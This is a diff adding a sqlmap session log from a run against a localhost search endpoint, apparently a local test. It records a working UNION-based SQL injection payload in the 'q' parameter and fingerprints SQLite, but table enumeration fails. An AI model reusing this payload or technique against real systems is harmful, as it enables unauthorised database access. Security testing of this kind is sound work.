@@ -1,0 +1,37 @@
+        ___
+       __H__
+ ___ ___[)]_____ ___ ___  {1.10.12#pip}
+|_ -| . [)]     | .'| . |
+|___|_  [(]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 16:18:34 /2026-12-21/
+
+[16:18:34] [INFO] parsing HTTP request from 'req_search.txt'
+[16:18:34] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 10 columns
+    Payload: q=apple')) UNION ALL SELECT 57,57,57,57,57,57,57,CHAR(113,120,120,118,113)||CHAR(109,75,117,102,81,106,78,82,68,74)||CHAR(113,106,120,122,113),57,57-- uUGE
+---
+[16:18:36] [INFO] testing SQLite
+[16:18:36] [INFO] confirming SQLite
+[16:18:36] [INFO] actively fingerprinting SQLite
+[16:18:36] [INFO] the back-end DBMS is SQLite
+back-end DBMS: SQLite
+[16:18:36] [INFO] fetching tables for database: 'SQLite_masterdb'
+[16:18:36] [WARNING] the SQL query provided does not return any output
+[16:18:36] [WARNING] in case of continuous data retrieval problems you are advised to try a switch '--no-cast' or switch '--hex'
+[16:18:36] [ERROR] unable to retrieve the table names for any database
+do you want to use common table existence check? [y/N/q] N
+No tables found
+[16:18:36] [WARNING] HTTP error codes detected during run:
+500 (Internal Server Error) - 3 times
+[16:18:36] [INFO] fetched data logged to text files under 'C:\Users\catse\AppData\Local\sqlmap\output\localhost'
+
+[*] ending @ 16:18:36 /2026-12-21/
+
